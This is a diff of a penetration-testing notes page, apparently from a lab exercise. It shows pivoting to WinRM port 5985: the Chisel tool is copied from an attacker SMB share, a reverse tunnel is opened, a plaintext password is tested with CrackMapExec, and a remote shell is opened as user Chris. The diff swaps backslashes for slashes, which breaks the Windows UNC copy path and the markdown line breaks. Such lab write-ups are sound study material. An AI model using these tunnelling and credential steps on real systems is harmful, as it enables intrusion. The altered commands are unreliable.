@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for Port Forwarding Pivot (5985 WinRM), with
   practical commands, exploitation workflow, validation steps, and pentesting
@@ -30,7 +30,7 @@ layout:
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Downloading and preparing files:**\
+**Downloading and preparing files:**/
 We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
@@ -43,12 +43,12 @@ We downloaded the compressed **Chisel** files, namely:
 After extracting the files, transfer the **Chisel** binary to the Windows target:
 
 ```bash
-copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
+copy //10.10.14.3/smb/chisel-windows.exe chisel-windows.exe
 ```
 
 <figure><img src="../../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Listening on the attacking machine with Chisel:**\
+**Listening on the attacking machine with Chisel:**/
 Launch **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
@@ -63,12 +63,12 @@ chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
 
 <figure><img src="../../.gitbook/assets/{67FDA5FA-CB70-4448-A6D8-C4DFFDA14342}.png" alt=""><figcaption></figcaption></figure>
 
-**Checking port forwarded with `lsof`:**\
+**Checking port forwarded with `lsof`:**/
 We have already verified that the port 5985 is well displayed after the redirection with the command:
 
 <figure><img src="../../.gitbook/assets/image (2494).png" alt=""><figcaption></figcaption></figure>
 
-**Connection with WinRM:**\
+**Connection with WinRM:**/
 We now used **CrackMapExec** to test the connection via **WinRM** on port 5985 redirected:
 
 ```bash
@@ -79,7 +79,7 @@ crackmapexec winrm 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../.gitbook/assets/{7D3C96BD-38E1-4A27-ABBD-256E01F7E278}.png" alt=""><figcaption></figcaption></figure>
 
-**Final connection with Evil-WinRM:**\
+**Final connection with Evil-WinRM:**/
 Finally, we used **Evil-WinRM** to get a remote shell as **Chris**:
 
 ```bash
